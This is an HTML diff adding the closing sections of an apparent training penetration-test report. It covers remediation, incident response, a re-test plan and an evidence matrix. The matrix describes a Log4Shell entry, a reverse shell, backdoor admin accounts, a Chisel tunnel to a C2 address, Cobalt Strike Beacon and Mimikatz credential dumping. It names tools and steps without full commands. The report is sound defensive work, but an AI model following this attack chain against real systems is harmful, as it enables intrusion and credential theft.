+                    <td>E-22</td>
+                    <td><span style="color: var(--low);">Open</span></td>
+                </tr>
+            </tbody>
+        </table>
+    </div>
+</section>
+
+<!-- BUSINESS IMPACT -->
+<section class="section" id="business-impact">
+    <div class="section-header">
+        <div class="section-tag">17 / Business Impact</div>
+        <h2>Business Impact Assessment</h2>
+    </div>
+
+    <div class="three-col">
+        <div class="card" style="border-top: 3px solid var(--critical);">
+            <h4 style="color: var(--critical); margin-bottom: 0.75rem;">Confidentiality</h4>
+            <p style="color: var(--text-secondary); font-size: 0.9rem;">
+                Complete breach of confidentiality. All Active Directory user credentials (50+ accounts) have been extracted as NTLM hashes. 
+                Enterprise network topology, group memberships, and computer inventory are fully exposed. Sensitive business data 
+                stored on PostgreSQL and file shares is at risk.
+            </p>
+        </div>
+        <div class="card" style="border-top: 3px solid var(--high);">
+            <h4 style="color: var(--high); margin-bottom: 0.75rem;">Integrity</h4>
+            <p style="color: var(--text-secondary); font-size: 0.9rem;">
+                System integrity is severely compromised. The attacker holds SYSTEM-level access through Cobalt Strike Beacon. 
+                Unauthorized registry modifications confirm ability to alter system security policies. AD objects could be modified 
+                to establish permanent backdoors.
+            </p>
+        </div>
+        <div class="card" style="border-top: 3px solid var(--medium);">
+            <h4 style="color: var(--medium); margin-bottom: 0.75rem;">Availability</h4>
+            <p style="color: var(--text-secondary); font-size: 0.9rem;">
+                While no denial-of-service was observed, the presence of Intel AMT provides the attacker with out-of-band power 
+                management capabilities. The attacker could disrupt VMware Horizon services, affecting all virtual desktop users 
+                and remote workers dependent on the infrastructure.
+            </p>
+        </div>
+    </div>
+
+    <div class="three-col">
+        <div class="card" style="border-top: 3px solid var(--accent-cyan);">
+            <h4 style="color: var(--accent-cyan); margin-bottom: 0.75rem;">Identity & Access</h4>
+            <p style="color: var(--text-secondary); font-size: 0.9rem;">
+                The entire identity infrastructure is compromised. With NTLM hashes for all accounts, the attacker can impersonate 
+                any user. Pass-the-Hash attacks provide seamless lateral movement without password cracking. Kerberos Golden Ticket 
+                generation is possible given domain-level access.
+            </p>
+        </div>
+        <div class="card" style="border-top: 3px solid var(--high);">
+            <h4 style="color: var(--high); margin-bottom: 0.75rem;">Lateral Movement</h4>
+            <p style="color: var(--text-secondary); font-size: 0.9rem;">
+                The attacker has mapped 30+ internal systems and established RDP connectivity to the Horizon gateway. 
+                With domain credentials and SMB access, lateral movement to any domain-joined system is technically feasible. 
+                The Chisel tunnel provides persistent internal network access from external locations.
+            </p>
+        </div>
+        <div class="card" style="border-top: 3px solid var(--critical);">
+            <h4 style="color: var(--critical); margin-bottom: 0.75rem;">Regulatory & Compliance</h4>
+            <p style="color: var(--text-secondary); font-size: 0.9rem;">
+                A breach of this magnitude may trigger regulatory reporting requirements depending on jurisdiction and industry. 
+                Data protection regulations (GDPR, PIPL, etc.) may require disclosure to affected individuals and authorities. 
+                The organization should consult legal counsel immediately.
+            </p>
+        </div>
+    </div>
+</section>
+
+<!-- INCIDENT RESPONSE -->
+<section class="section" id="incident-response">
+    <div class="section-header">
+        <div class="section-tag">18 / Incident Response</div>
+        <h2>Incident Response Roadmap</h2>
+    </div>
+
+    <div class="timeline">
+        <div class="timeline-item critical">
+            <div class="timeline-time">0–24 Hours</div>
+            <div class="timeline-title">Immediate Containment</div>
+            <div class="timeline-desc">
+                <ul style="padding-left: 1.2rem; margin-top: 0.5rem;">
+                    <li>Isolate all affected systems from the network immediately</li>
+                    <li>Disable unauthorized accounts: ali, omar4</li>
+                    <li>Block C2 IP 169.58.82.229 at perimeter firewall</li>
+                    <li>Revoke all active Kerberos tickets (krbtgt password reset twice)</li>
+                    <li>Preserve memory dumps from compromised hosts for forensic analysis</li>
+                </ul>
+            </div>
+        </div>
+        <div class="timeline-item high">
+            <div class="timeline-time">24–72 Hours</div>
+            <div class="timeline-title">Eradication</div>
+            <div class="timeline-desc">
+                <ul style="padding-left: 1.2rem; margin-top: 0.5rem;">
+                    <li>Remove Cobalt Strike Beacon artifacts and persistence mechanisms</li>
+                    <li>Reset LocalAccountTokenFilterPolicy registry value</li>
+                    <li>Delete unauthorized shares, scheduled tasks, and WMI subscriptions</li>
+                    <li>Scan all domain-joined systems for additional beacons or implants</li>
+                    <li>Rebuild VMware Horizon server from known-good image</li>
+                </ul>
+            </div>
+        </div>
+        <div class="timeline-item high">
+            <div class="timeline-time">1–2 Weeks</div>
+            <div class="timeline-title">Recovery & Hardening</div>
+            <div class="timeline-desc">
+                <ul style="padding-left: 1.2rem; margin-top: 0.5rem;">
+                    <li>Force password reset for all AD users (50+ accounts)</li>
+                    <li>Patch Log4j to version 2.17.1+ across all Java applications</li>
+                    <li>Upgrade Python 2.7.11 to supported Python 3.x</li>
+                    <li>Disable or secure Intel AMT with strong passwords</li>
+                    <li>Implement network segmentation between DMZ and internal networks</li>
+                </ul>
+            </div>
+        </div>
+        <div class="timeline-item medium">
+            <div class="timeline-time">Long Term</div>
+            <div class="timeline-title">Security Architecture Improvement</div>
+            <div class="timeline-desc">
+                <ul style="padding-left: 1.2rem; margin-top: 0.5rem;">
+                    <li>Deploy EDR (Endpoint Detection and Response) on all endpoints</li>
+                    <li>Implement SIEM with correlation rules for Cobalt Strike indicators</li>
+                    <li>Enforce SMB signing and disable legacy protocols (SMBv1)</li>
+                    <li>Deploy privileged access management (PAM) solution</li>
+                    <li>Conduct quarterly penetration testing and red team exercises</li>
+                </ul>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- REMEDIATION -->
+<section class="section" id="remediation">
+    <div class="section-header">
+        <div class="section-tag">19 / Remediation</div>
+        <h2>Remediation Plan</h2>
+    </div>
+
+    <div class="table-wrap">
+        <table>
+            <thead>
+                <tr>
+                    <th>Priority</th>
+                    <th>Finding</th>
+                    <th>Recommendation</th>
+                    <th>Timeline</th>
+                </tr>
+            </thead>
+            <tbody>
+                <tr>
+                    <td><span class="severity critical">P1</span></td>
+                    <td>Log4Shell (CVE-2021-44228)</td>
+                    <td>Upgrade Log4j to 2.17.1+. Apply VMware Horizon patches. Verify no remaining JNDI lookup capabilities.</td>
+                    <td>24 hours</td>
+                </tr>
+                <tr>
+                    <td><span class="severity critical">P1</span></td>
+                    <td>Cobalt Strike Beacon</td>
+                    <td>Isolate affected systems. Hunt for beacon artifacts across all endpoints. Rebuild compromised servers.</td>
+                    <td>24 hours</td>
+                </tr>
+                <tr>
+                    <td><span class="severity critical">P1</span></td>
+                    <td>Extracted Credentials</td>
+                    <td>Reset ALL passwords enterprise-wide. Revoke Kerberos tickets. Enable MFA for all remote access.</td>
+                    <td>48 hours</td>
+                </tr>
+                <tr>
+                    <td><span class="severity high">P2</span></td>
+                    <td>Python 2.7.11 EOL</td>
+                    <td>Migrate applications to Python 3.11+. Remove Python 2.7.11 from all systems immediately.</td>
+                    <td>1 week</td>
+                </tr>
+                <tr>
+                    <td><span class="severity high">P2</span></td>
+                    <td>Intel AMT Exposure</td>
+                    <td>Configure strong AMT passwords or disable AMT if not required. Restrict AMT to management VLAN only.</td>
+                    <td>1 week</td>
+                </tr>
+                <tr>
+                    <td><span class="severity high">P2</span></td>
+                    <td>Unauthorized Accounts</td>
+                    <td>Delete ali and omar4 accounts. Audit all local admin group memberships. Implement account monitoring.</td>
+                    <td>24 hours</td>
+                </tr>
+                <tr>
+                    <td><span class="severity high">P2</span></td>
+                    <td>PostgreSQL Exposure</td>
+                    <td>Bind PostgreSQL to localhost only. Implement strong authentication. Apply latest PostgreSQL patches.</td>
+                    <td>1 week</td>
+                </tr>
+                <tr>
+                    <td><span class="severity medium">P3</span></td>
+                    <td>Guest Account</td>
+                    <td>Disable Guest account via Group Policy. Audit all built-in accounts for unnecessary enablement.</td>
+                    <td>48 hours</td>
+                </tr>
+                <tr>
+                    <td><span class="severity medium">P3</span></td>
+                    <td>SMB Security</td>
+                    <td>Enforce SMB signing via GPO. Disable SMBv1. Restrict SMB access to authorized subnets only.</td>
+                    <td>1 week</td>
+                </tr>
+                <tr>
+                    <td><span class="severity low">P4</span></td>
+                    <td>HTTP Security Headers</td>
+                    <td>Enable HttpOnly and Secure flags on all cookies. Implement HSTS and CSP headers.</td>
+                    <td>2 weeks</td>
+                </tr>
+            </tbody>
+        </table>
+    </div>
+</section>
+
+<!-- RE-TEST -->
+<section class="section" id="re-test">
+    <div class="section-header">
+        <div class="section-tag">20 / Re-Test Plan</div>
+        <h2>Security Re-Test Plan</h2>
+        <p class="lead">Validation procedures to confirm successful remediation before returning to production.</p>
+    </div>
+
+    <div class="three-col">
+        <div class="card">
+            <h4 style="color: var(--accent-cyan); margin-bottom: 0.75rem;">01. Infrastructure Validation</h4>
+            <ul style="color: var(--text-secondary); font-size: 0.85rem; padding-left: 1.2rem;">
+                <li>Verify Log4j version >= 2.17.1 on all systems</li>
+                <li>Confirm Python 2.7.11 removal</li>
+                <li>Validate Intel AMT is disabled or secured</li>
+                <li>Confirm PostgreSQL is bound to localhost</li>
+                <li>Verify Oracle J2EE examples removed</li>
+            </ul>
+        </div>
+        <div class="card">
+            <h4 style="color: var(--accent-cyan); margin-bottom: 0.75rem;">02. Account & Access Validation</h4>
+            <ul style="color: var(--text-secondary); font-size: 0.85rem; padding-left: 1.2rem;">
+                <li>Verify ali and omar4 accounts deleted from all systems</li>
+                <li>Confirm all passwords reset enterprise-wide</li>
+                <li>Validate Guest account disabled</li>
+                <li>Verify LocalAccountTokenFilterPolicy restored</li>
+                <li>Confirm MFA enabled for remote access</li>
+            </ul>
+        </div>
+        <div class="card">
+            <h4 style="color: var(--accent-cyan); margin-bottom: 0.75rem;">03. Threat Removal Validation</h4>
+            <ul style="color: var(--text-secondary); font-size: 0.85rem; padding-left: 1.2rem;">
+                <li>Hunt for Cobalt Strike beacons across all endpoints</li>
+                <li>Verify no unauthorized scheduled tasks or services</li>
+                <li>Check for rogue registry run keys</li>
+                <li>Validate no unauthorized SMB shares</li>
+                <li>Confirm Chisel and tunneling tools removed</li>
+            </ul>
+        </div>
+    </div>
+
+    <div class="three-col">
+        <div class="card">
+            <h4 style="color: var(--accent-cyan); margin-bottom: 0.75rem;">04. Network Security Validation</h4>
+            <ul style="color: var(--text-secondary); font-size: 0.85rem; padding-left: 1.2rem;">
+                <li>Verify network segmentation between DMZ and LAN</li>
+                <li>Confirm SMB signing enforced via GPO</li>
+                <li>Validate firewall rules block external C2 IPs</li>
+                <li>Test proxy and tunnel detection capabilities</li>
+                <li>Verify RDP restricted to authorized jump hosts</li>
+            </ul>
+        </div>
+        <div class="card">
+            <h4 style="color: var(--accent-cyan); margin-bottom: 0.75rem;">05. Monitoring Validation</h4>
+            <ul style="color: var(--text-secondary); font-size: 0.85rem; padding-left: 1.2rem;">
+                <li>Confirm EDR deployed and reporting on all endpoints</li>
+                <li>Validate SIEM correlation rules for Mimikatz usage</li>
+                <li>Test alerting for unauthorized account creation</li>
+                <li>Verify logging of PowerShell execution</li>
+                <li>Confirm credential dump detection active</li>
+            </ul>
+        </div>
+        <div class="card">
+            <h4 style="color: var(--accent-cyan); margin-bottom: 0.75rem;">06. Re-Test Schedule</h4>
+            <ul style="color: var(--text-secondary); font-size: 0.85rem; padding-left: 1.2rem;">
+                <li>Immediate re-scan after P1 remediation (24-48h)</li>
+                <li>Full penetration test after P2 remediation (1 week)</li>
+                <li>Quarterly vulnerability assessments</li>
+                <li>Annual red team exercise</li>
+                <li>Continuous purple team validation</li>
+            </ul>
+        </div>
+    </div>
+</section>
+
+<!-- EVIDENCE GALLERY -->
+<section class="section" id="evidence-gallery">
+    <div class="section-header">
+        <div class="section-tag">21 / Evidence Gallery</div>
+        <h2>Digital Evidence Gallery</h2>
+        <p class="lead">Complete collection of evidence artifacts captured during the assessment.</p>
+    </div>
+
+    <div class="gallery-grid">
+        <div class="gallery-item" onclick="openLightbox(0)">
+            <img src="images/E-01.png" alt="E-01" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-01</div>
+                <div class="title">Log4jHorizon Toolkit</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(1)">
+            <img src="images/E-02.png" alt="E-02" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-02</div>
+                <div class="title">Reverse Shell Callback</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(2)">
+            <img src="images/E-03.png" alt="E-03" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-03</div>
+                <div class="title">Local Account Creation</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(3)">
+            <img src="images/E-04.png" alt="E-04" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-04</div>
+                <div class="title">Chisel Tool Transfer</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(4)">
+            <img src="images/E-05.png" alt="E-05" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-05</div>
+                <div class="title">Account Creation Confirm</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(5)">
+            <img src="images/E-06.png" alt="E-06" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-06</div>
+                <div class="title">Chisel Client</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(6)">
+            <img src="images/E-07.png" alt="E-07" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-07</div>
+                <div class="title">Chisel Server</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(7)">
+            <img src="images/E-08.png" alt="E-08" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-08</div>
+                <div class="title">ncat Proxy Relay</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(8)">
+            <img src="images/E-09.png" alt="E-09" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-09</div>
+                <div class="title">VMware Horizon Portal</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(9)">
+            <img src="images/E-10.png" alt="E-10" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-10</div>
+                <div class="title">xfreerdp3 Connection</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(10)">
+            <img src="images/E-11.png" alt="E-11" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-11</div>
+                <div class="title">RDP Login Screen</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(11)">
+            <img src="images/E-12.png" alt="E-12" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-12</div>
+                <div class="title">SMB Enumeration</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(12)">
+            <img src="images/E-13.png" alt="E-13" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-13</div>
+                <div class="title">Full Port Scan</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(13)">
+            <img src="images/E-14.png" alt="E-14" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-14</div>
+                <div class="title">Top 1000 Ports</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(14)">
+            <img src="images/E-15.png" alt="E-15" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-15</div>
+                <div class="title">Aggressive Scan</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(15)">
+            <img src="images/E-16.png" alt="E-16" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-16</div>
+                <div class="title">OS Detection</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(16)">
+            <img src="images/E-17.png" alt="E-17" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-17</div>
+                <div class="title">SMB & Vuln Scan</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(17)">
+            <img src="images/E-18.png" alt="E-18" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-18</div>
+                <div class="title">Python CVEs (1)</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(18)">
+            <img src="images/E-19.png" alt="E-19" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-19</div>
+                <div class="title">Python CVEs (2)</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(19)">
+            <img src="images/E-20.png" alt="E-20" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-20</div>
+                <div class="title">Intel AMT Enum</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(20)">
+            <img src="images/E-21.png" alt="E-21" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-21</div>
+                <div class="title">Local Users</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(21)">
+            <img src="images/E-22.png" alt="E-22" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-22</div>
+                <div class="title">File System</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(22)">
+            <img src="images/E-23.png" alt="E-23" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-23</div>
+                <div class="title">Windows Directory</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(23)">
+            <img src="images/E-24.png" alt="E-24" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-24</div>
+                <div class="title">AD Users (1)</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(24)">
+            <img src="images/E-25.png" alt="E-25" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-25</div>
+                <div class="title">AD Users (2)</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(25)">
+            <img src="images/E-26.png" alt="E-26" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-26</div>
+                <div class="title">AD Groups</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(26)">
+            <img src="images/E-27.png" alt="E-27" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-27</div>
+                <div class="title">AD Computers</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(27)">
+            <img src="images/E-28.png" alt="E-28" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-28</div>
+                <div class="title">AD Reports</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(28)">
+            <img src="images/E-29.png" alt="E-29" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-29</div>
+                <div class="title">Cobalt Strike Config</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(29)">
+            <img src="images/E-30.png" alt="E-30" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-30</div>
+                <div class="title">Beacon Deployment</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(30)">
+            <img src="images/E-31.png" alt="E-31" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-31</div>
+                <div class="title">Process List</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(31)">
+            <img src="images/E-32.png" alt="E-32" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-32</div>
+                <div class="title">Detailed Processes</div>
+            </div>
+        </div>
+        <div class="gallery-item" onclick="openLightbox(32)">
+            <img src="images/E-33.png" alt="E-33" loading="lazy">
+            <div class="gallery-meta">
+                <div class="id">E-33</div>
+                <div class="title">Credential Dumping</div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- APPENDIX -->
+<section class="section" id="appendix">
+    <div class="section-header">
+        <div class="section-tag">22 / Technical Appendix</div>
+        <h2>Evidence → Finding → Attack Stage Matrix</h2>
+    </div>
+
+    <div class="table-wrap">
+        <table>
+            <thead>
+                <tr>
+                    <th>Evidence ID</th>
+                    <th>Figure</th>
+                    <th>Attack Phase</th>
+                    <th>Primary Finding</th>
+                    <th>Description</th>
+                </tr>
+            </thead>
+            <tbody>
+                <tr><td>E-01</td><td>Figure 01</td><td>Initial Access</td><td>F-001</td><td>Log4jHorizon toolkit cloned and prepared for JNDI injection</td></tr>
+                <tr><td>E-02</td><td>Figure 02</td><td>Initial Access</td><td>F-001</td><td>Reverse shell callback received on ncat:8080 from target</td></tr>
+                <tr><td>E-03</td><td>Figure 03</td><td>Persistence</td><td>F-006</td><td>PowerShell New-LocalUser and Add-LocalGroupMember execution</td></tr>
+                <tr><td>E-04</td><td>Figure 09</td><td>Defense Evasion</td><td>F-010</td><td>Start-BitsTransfer downloading Chisel via native Windows tool</td></tr>
+                <tr><td>E-05</td><td>Figure 04</td><td>Persistence</td><td>F-006</td><td>Confirmation of ali account creation in Administrators group</td></tr>
+                <tr><td>E-06</td><td>Figure 06</td><td>Defense Evasion</td><td>F-010</td><td>Chisel client connecting to attacker C2 server</td></tr>
+                <tr><td>E-07</td><td>Figure 07</td><td>Defense Evasion</td><td>F-010</td><td>Chisel server accepting reverse tunnel session</td></tr>
+                <tr><td>E-08</td><td>Figure 08</td><td>Defense Evasion</td><td>F-010</td><td>ncat relay forwarding proxychains to Chisel SOCKS</td></tr>
+                <tr><td>E-09</td><td>Figure —</td><td>Lateral Movement</td><td>F-016</td><td>VMware Horizon HTML Access portal (192.168.11.6)</td></tr>
+                <tr><td>E-10</td><td>Figure —</td><td>Lateral Movement</td><td>F-016</td><td>xfreerdp3 RDP connection via proxychains</td></tr>
+                <tr><td>E-11</td><td>Figure —</td><td>Lateral Movement</td><td>F-016</td><td>RDP login screen for CONN domain with ali credentials</td></tr>
+                <tr><td>E-12</td><td>Figure 12</td><td>Discovery</td><td>F-014</td><td>SMB enumeration scripts against 192.168.8.0/24</td></tr>
+                <tr><td>E-13</td><td>Figure 13</td><td>Discovery</td><td>F-009</td><td>Full TCP port scan revealing 14 open ports</td></tr>
+                <tr><td>E-14</td><td>Figure 10</td><td>Discovery</td><td>F-008, F-009</td><td>Top 1000 port scan with service detection</td></tr>
+                <tr><td>E-15</td><td>Figure 11</td><td>Discovery</td><td>F-013</td><td>Aggressive scan with HTTP headers and certificates</td></tr>
+                <tr><td>E-16</td><td>Figure 14</td><td>Discovery</td><td>F-008</td><td>OS fingerprinting confirming VMware virtual environment</td></tr>
+                <tr><td>E-17</td><td>Figure 15</td><td>Discovery</td><td>F-014</td><td>smbclient share listing and vulnerability scan start</td></tr>
+                <tr><td>E-18</td><td>Figure 16</td><td>Discovery</td><td>F-005</td><td>Python 2.7.11 vulnerability list part 1</td></tr>
+                <tr><td>E-19</td><td>Figure 17</td><td>Discovery</td><td>F-005, F-013</td><td>Python CVEs continued and Nessus fingerprint</td></tr>
+                <tr><td>E-20</td><td>Figure 18</td><td>Discovery</td><td>F-008, F-011</td><td>Intel AMT HTTP enumeration showing exposed paths</td></tr>
+                <tr><td>E-21</td><td>Figure 05</td><td>Discovery</td><td>F-006, F-007, F-012</td><td>Local user enumeration revealing unauthorized accounts</td></tr>
+                <tr><td>E-22</td><td>Figure 24</td><td>Discovery</td><td>F-017</td><td>File system enumeration of C:\ and user profiles</td></tr>
+                <tr><td>E-23</td><td>Figure 25</td><td>Discovery</td><td>F-017</td><td>Windows system directory contents</td></tr>
+                <tr><td>E-24</td><td>Figure 19</td><td>Discovery</td><td>F-004</td><td>AD user enumeration via PowerShell (part 1)</td></tr>
+                <tr><td>E-25</td><td>Figure 20</td><td>Discovery</td><td>F-004</td><td>AD user enumeration continued (part 2)</td></tr>
+                <tr><td>E-26</td><td>Figure 21</td><td>Discovery</td><td>F-004</td><td>AD group enumeration including privileged groups</td></tr>
+                <tr><td>E-27</td><td>Figure 22</td><td>Discovery</td><td>F-004</td><td>AD computer enumeration (30+ systems)</td></tr>
+                <tr><td>E-28</td><td>Figure 23</td><td>Discovery</td><td>F-004</td><td>AD reports exported to CSV files</td></tr>
+                <tr><td>E-29</td><td>Figure 26</td><td>Command & Control</td><td>F-002</td><td>Cobalt Strike stageless beacon configuration</td></tr>
+                <tr><td>E-30</td><td>Figure 27</td><td>Command & Control</td><td>F-002, F-010</td><td>Beacon deployment and registry modification</td></tr>
+                <tr><td>E-31</td><td>Figure 28</td><td>Command & Control</td><td>F-002</td><td>Cobalt Strike process list showing beacon as SYSTEM</td></tr>
+                <tr><td>E-32</td><td>Figure 29</td><td>Command & Control</td><td>F-002</td><td>Detailed process enumeration via Beacon</td></tr>
+                <tr><td>E-33</td><td>Figure 30</td><td>Credential Access</td><td>F-003</td><td>hashdump and Mimikatz logonpasswords execution</td></tr>
+            </tbody>
+        </table>
+    </div>
+</section>
+
+<!-- FOOTER -->
+<footer class="report-footer">
+    <h3>PixelMind Training Hub</h3>
+    <p style="font-size: 1rem; color: var(--text-secondary); margin-bottom: 1rem;">Cybersecurity Security Assessment</p>
+    <p><strong>Target:</strong> 223.94.85.25:2443</p>
+    <p style="margin-top: 1rem;">
+        <strong>Prepared by:</strong><br>
+        ياسر أمين المنبهي<br>
+        محمد محمد شماخ<br>
+        أسامة أحمد المطري
+    </p>
+    <p style="margin-top: 1rem;">
+        <strong>Supervisor:</strong> المهندس شهاب الحيي
+    </p>
+    <div class="confidential">Confidential — August 2026</div>
+</footer>
+
+</main>
+
+<!-- Lightbox -->
+<div class="lightbox" id="lightbox" onclick="closeLightbox(event)">
+    <button class="lightbox-close" onclick="closeLightbox(event)">×</button>
+    <button class="lightbox-nav lightbox-prev" onclick="navigateLightbox(-1)">‹</button>
+    <button class="lightbox-nav lightbox-next" onclick="navigateLightbox(1)">›</button>
+    <div class="lightbox-content" onclick="event.stopPropagation()">
+        <img id="lightbox-img" src="" alt="">
+        <div class="lightbox-info" id="lightbox-info"></div>
+    </div>
+</div>
+
+<!-- Back to Top -->
+<button class="back-to-top" id="backToTop" onclick="scrollToTop()">↑</button>
+
+<!-- Print Button -->
+<button class="print-btn" onclick="window.print()">🖨 Print / Export PDF</button>
+
+<script>
+// ===== LIGHTBOX =====
+const evidenceData = [
+    { id: 'E-01', fig: 'Figure 01', title: 'Log4jHorizon Exploitation Toolkit', desc: 'Cloning of Log4jHorizon repository including rogue-jndi submodule for JNDI injection payload delivery.', src: 'images/E-01.png' },
+    { id: 'E-02', fig: 'Figure 02', title: 'Reverse Shell Callback', desc: 'ncat listener on port 8080 receiving connection from target IP. Interactive Windows shell confirmed.', src: 'images/E-02.png' },
+    { id: 'E-03', fig: 'Figure 03', title: 'Local Account Creation (PowerShell)', desc: 'Execution of New-LocalUser and Add-LocalGroupMember to create persistent administrative account.', src: 'images/E-03.png' },
+    { id: 'E-04', fig: 'Figure 09', title: 'Tool Transfer via BitsTransfer', desc: 'Start-BitsTransfer used to download Chisel binary from GitHub to compromised host.', src: 'images/E-04.png' },
+    { id: 'E-05', fig: 'Figure 04', title: 'Account Creation Confirmation', desc: 'Repeated execution confirming account "ali" exists and is member of Administrators.', src: 'images/E-05.png' },
+    { id: 'E-06', fig: 'Figure 06', title: 'Chisel Client Connection', desc: 'Windows client connecting to attacker C2 server at 169.58.82.229:9090.', src: 'images/E-06.png' },
+    { id: 'E-07', fig: 'Figure 07', title: 'Chisel Server Listener', desc: 'Attacker-side Chisel server with reverse tunneling enabled and session established.', src: 'images/E-07.png' },
+    { id: 'E-08', fig: 'Figure 08', title: 'ncat Proxy Relay', desc: 'ncat relay on port 7070 forwarding to Chisel SOCKS proxy on 127.0.0.1:1080.', src: 'images/E-08.png' },
+    { id: 'E-09', fig: 'Figure —', title: 'VMware Horizon HTML Access', desc: 'VMware Horizon portal accessed at 192.168.11.6 showing download and HTML access options.', src: 'images/E-09.png' },
+    { id: 'E-10', fig: 'Figure —', title: 'xfreerdp3 RDP Connection', desc: 'proxychains xfreerdp3 connecting to 192.168.11.6:3389 via tunnel chain.', src: 'images/E-10.png' },
+    { id: 'E-11', fig: 'Figure —', title: 'RDP Login Screen', desc: 'FreeRDP session showing Windows login for CONN domain with ali account.', src: 'images/E-11.png' },
+    { id: 'E-12', fig: 'Figure 12', title: 'SMB Enumeration', desc: 'proxychains nmap with smb-enum scripts against 192.168.8.0/24 subnet.', src: 'images/E-12.png' },
+    { id: 'E-13', fig: 'Figure 13', title: 'Full Port Scan (-p-)', desc: 'Complete TCP port scan revealing 14 open ports including RPC, PostgreSQL, and Intel AMT.', src: 'images/E-13.png' },
+    { id: 'E-14', fig: 'Figure 10', title: 'Top 1000 Port Scan', desc: 'Nmap -sV --top-ports 1000 revealing core services on target 192.168.8.119.', src: 'images/E-14.png' },
+    { id: 'E-15', fig: 'Figure 11', title: 'Aggressive Scan (-A)', desc: 'Comprehensive aggressive scan showing HTTP headers, certificates, and service details.', src: 'images/E-15.png' },
+    { id: 'E-16', fig: 'Figure 14', title: 'OS Detection & Traceroute', desc: 'Nmap OS fingerprinting and traceroute results confirming virtualized Windows environment.', src: 'images/E-16.png' },
+    { id: 'E-17', fig: 'Figure 15', title: 'SMB Enumeration & Vulnerability Scan', desc: 'smbclient share listing and Nmap NSE vulnerability scan initiation against target services.', src: 'images/E-17.png' },
+    { id: 'E-18', fig: 'Figure 16', title: 'Python 2.7.11 Vulnerabilities (Part 1)', desc: 'Nmap vulners script output showing critical and high CVEs in Python 2.7.11.', src: 'images/E-18.png' },
+    { id: 'E-19', fig: 'Figure 17', title: 'Python 2.7.11 Vulnerabilities (Part 2)', desc: 'Continued vulnerability listing and HTTP enumeration results.', src: 'images/E-19.png' },
+    { id: 'E-20', fig: 'Figure 18', title: 'Intel AMT HTTP Enumeration', desc: 'http-enum script revealing /blog/, /wiki/, /wordpress/, /j2ee/examples/ paths on Intel AMT service.', src: 'images/E-20.png' },
+    { id: 'E-21', fig: 'Figure 05', title: 'Local User Enumeration', desc: 'net user and Get-LocalUser output showing all local accounts including unauthorized ali and omar4.', src: 'images/E-21.png' },
+    { id: 'E-22', fig: 'Figure 24', title: 'File System Enumeration', desc: 'Directory listing of C:\, C:\Users, and Administrator profile contents.', src: 'images/E-22.png' },
